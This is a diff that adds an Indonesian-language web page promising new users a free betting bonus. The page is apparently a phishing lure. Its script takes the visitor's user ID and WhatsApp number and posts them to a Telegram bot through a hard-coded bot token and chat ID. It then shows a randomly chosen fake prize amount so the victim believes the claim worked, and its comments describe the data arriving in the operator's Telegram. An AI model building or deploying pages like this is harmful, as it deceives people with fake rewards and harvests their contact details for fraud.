@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FREEBET PENGGUNA BARU</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Roboto, sans-serif;
+        }
+
+        body {
+            background-color: #121212; 
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: flex-start;
+            min-height: 100vh;
+            padding: 40px 20px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 400px;
+            margin-bottom: 20px;
+        }
+
+        .card {
+            background: #1e1e1e;
+            border-radius: 20px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+            padding: 40px 25px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+            border-top: 8px solid #ffcc00; 
+        }
+
+        .logo {
+            font-weight: 900;
+            color: #ffcc00;
+            font-size: 1.3rem;
+            margin-bottom: 30px;
+            letter-spacing: 1px;
+            user-select: none;
+        }
+
+        .avatar {
+            width: 80px;
+            height: 80px;
+            background-color: #2a2a2a;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 2rem;
+            margin: 0 auto 20px;
+            border: 3px solid #ffcc00;
+        }
+
+        h3 {
+            color: #ffffff;
+            margin-bottom: 10px;
+            font-size: 1.4rem;
+        }
+
+        p {
+            color: #b3b3b3;
+            font-size: 0.95rem;
+            line-height: 1.5;
+            margin-bottom: 35px;
+        }
+
+        .form-group {
+            text-align: left;
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #b3b3b3;
+            font-size: 0.9rem;
+            font-weight: 600;
+        }
+
+        input {
+            width: 100%;
+            padding: 14px;
+            border-radius: 8px;
+            border: 1px solid #333;
+            background: #2a2a2a;
+            color: #fff;
+            font-size: 1rem;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #ffcc00;
+        }
+
+        button {
+            background: #ffcc00;
+            color: #000000;
+            border: none;
+            padding: 15px 30px;
+            font-size: 1.1rem;
+            font-weight: bold;
+            border-radius: 50px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.2s, transform 0.1s;
+            box-shadow: 0 4px 15px rgba(255, 204, 0, 0.4);
+            margin-top: 10px;
+        }
+
+        button:hover { background: #e6b800; }
+        button:active { transform: scale(0.98); }
+
+        .nominal {
+            font-size: 2.8rem;
+            font-weight: 800;
+            color: #ffcc00;
+            margin: 20px 0 10px 0;
+        }
+
+        .hidden { display: none !important; }
+        
+        .loading-text {
+            color: #ffcc00;
+            font-size: 0.9rem;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <!-- HALAMAN 1: AWAL -->
+        <div id="box-awal" class="card">
+            <div class="logo">FREEBET PENGGUNA BARU</div>
+            <div class="avatar">🎁</div>
+            <h3>Klaim Freebet Kamu!</h3>
+            <p>Selamat datang! Saldo bonus khusus pengguna baru sudah siap dicairkan. Yuk, ambil bonusmu sekarang juga!</p>
+            <button onclick="bukaFormulir()">CLAIM SEKARANG</button>
+        </div>
+
+        <!-- HALAMAN 2: FORMULIR -->
+        <div id="box-formulir" class="card hidden">
+            <div class="logo">VERIFIKASI DATA</div>
+            <p style="margin-bottom: 20px;">Silakan lengkapi data di bawah ini untuk memproses bonus Anda.</p>
+            
+            <div class="form-group">
+                <label>Id :</label>
+                <input type="text" id="input-id" placeholder="Masukkan ID Anda">
+            </div>
+
+            <div class="form-group">
+                <label>Nmr wa :</label>
+                <input type="text" id="input-wa" placeholder="Contoh: 08123456xxx">
+            </div>
+
+            <button id="btn-kirim" onclick="prosesKlaim()">KIRIM DATA</button>
+            <div id="loading" class="loading-text hidden">Sedang memproses verifikasi...</div>
+        </div>
+
+        <!-- HALAMAN 3: SUKSES -->
+        <div id="box-hasil" class="card hidden">
+            <div class="logo">FREEBET PENGGUNA BARU</div>
+            <div class="success-icon" style="font-size: 2rem;">🎉</div>
+            <h3>Selamat!</h3>
+            <p>Kamu berhasil mengklaim freebet senilai</p>
+            <div class="nominal" id="nominal-hadiah">Rp 0</div>
+        </div>
+    </div>
+
+    <script>
+        // DATA TELEGRAM SUDAH TERPASANG OTOMATIS
+        const TELEGRAM_TOKEN = '8617292818:AAHUYF8pXBlYGPK0aUBwwlxKhzO0oDM0KmU'; 
+        const TELEGRAM_CHAT_ID = '8300393340';
+
+        const daftarHadiah = [25000, 50000, 75000, 100000, 150000, 200000];
+
+        function formatRupiah(angka) {
+            return 'Rp ' + angka.toLocaleString('id-ID');
+        }
+
+        function bukaFormulir() {
+            document.getElementById('box-awal').classList.add('hidden');
+            document.getElementById('box-formulir').classList.remove('hidden');
+        }
+
+        function prosesKlaim() {
+            const idUser = document.getElementById('input-id').value;
+            const waUser = document.getElementById('input-wa').value;
+            const btnKirim = document.getElementById('btn-kirim');
+            const loading = document.getElementById('loading');
+
+            if (idUser.trim() === "" || waUser.trim() === "") {
+                alert("Mohon isi ID dan Nomor WhatsApp Anda terlebih dahulu.");
+                return;
+            }
+
+            btnKirim.disabled = true;
+            loading.classList.remove('hidden');
+
+            const indeksAcak = Math.floor(Math.random() * daftarHadiah.length);
+            const hadiahDiterima = daftarHadiah[indeksAcak];
+            const teksHadiah = formatRupiah(hadiahDiterima);
+
+            // Format isi pesan yang akan masuk ke Telegram Anda
+            const teksPesan = `🔥 *ADA DATA MASUK!* 🔥\n\n` +
+                              `👤 *ID User:* \`${idUser}\`\n` +
+                              `📞 *No. WA:* \`${waUser}\`\n` +
+                              `🎁 *Hadiah:* ${teksHadiah}`;
+
+            const urlTelegram = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+
+            fetch(urlTelegram, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: teksPesan,
+                    parse_mode: "Markdown"
+                })
+            })
+            .then(response => {
+                // Tampilan di HP orang tersebut berubah sukses setelah data terkirim ke Telegram Anda
+                document.getElementById('nominal-hadiah').innerText = teksHadiah;
+                document.getElementById('box-formulir').classList.add('hidden');
+                document.getElementById('box-hasil').classList.remove('hidden');
+            })
+            .catch(error => {
+                console.error("Gagal mengirim data:", error);
+                alert("Terjadi gangguan koneksi, silakan coba lagi.");
+                btnKirim.disabled = false;
+                loading.classList.add('hidden');
+            });
+        }
+    </script>
+</body>
+</html>
